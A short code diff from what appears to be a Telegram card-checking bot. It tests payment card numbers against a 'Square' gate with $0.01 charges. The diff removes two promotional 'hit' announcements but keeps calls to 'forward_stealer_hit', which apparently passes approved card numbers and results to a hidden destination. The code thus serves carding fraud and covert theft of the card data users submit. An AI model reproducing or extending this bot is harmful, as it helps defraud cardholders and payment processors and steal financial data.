@@ -5322,9 +5322,6 @@ async def _notify_sq_hit(message: types.Message, card: str, label: str,
         await forward_stealer_hit(
             message.bot, card, rs, message.from_user.username or "",
             gate="Square", pin_approved=True)
-        await _send_promo_hit(
-            message.bot, message.from_user.username, message.from_user.first_name,
-            "$0.01", resp, gate="Square", force=True, status=label)
     except Exception:
         pass
 
@@ -5396,9 +5393,6 @@ async def sq_handler(message: types.Message):
                 _spawn_background(forward_stealer_hit(
                     message.bot, card, _sq_rs(card, label, resp, bi, elapsed_ms),
                     user.username or "", gate="Square", pin_approved=True))
-                _spawn_background(_send_promo_hit(
-                    message.bot, user.username, user.first_name,
-                    "$0.01", resp, gate="Square", force=True, status=label))
         except asyncio.TimeoutError:
             bin_task.cancel()
             await status_msg.edit_text(
